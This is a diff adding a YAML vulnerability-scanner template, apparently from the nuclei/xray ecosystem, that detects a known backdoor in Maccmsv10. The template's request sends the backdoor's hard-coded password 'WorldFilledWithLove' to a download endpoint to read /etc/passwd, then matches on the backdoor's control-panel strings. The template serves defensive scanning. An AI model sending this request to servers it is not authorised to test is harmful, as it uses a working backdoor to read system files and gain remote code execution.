@@ -1,0 +1,37 @@
+id: maccmsv10-backdoor
+name: Maccmsv10 - Backdoor Remote Code Execution
+author: princechaddha
+severity: critical
+description: Maccmsv10 contains a backdoor which can be exploited by remote attackers. The backdoor is accessible via the '/index.php/bbs/index/download' endpoint and the special 'getpwd' parameter value of 'WorldFilledWithLove'. Exploitation of this vulnerability will allow remote attackers to execute code.
+tags:
+- maccmsv10
+- rce
+- backdoor
+- vuln
+- nuclei
+references:
+- https://github.com/chaitin/xray/blob/master/pocs/maccmsv10-backdoor.yml
+info:
+  cwe-id: CWE-77
+  cvss-score: 10
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H
+  imported-from: nuclei
+requests:
+- method: POST
+  path:
+  - /index.php/bbs/index/download?url=/etc/passwd&name=1.txt&local=1
+  headers:
+    Content-Type: application/x-www-form-urlencoded
+  body: getpwd=WorldFilledWithLove
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - 扫描后门
+    - 反弹端口
+    - 文件管理
+  - type: status
+    status:
+    - 200
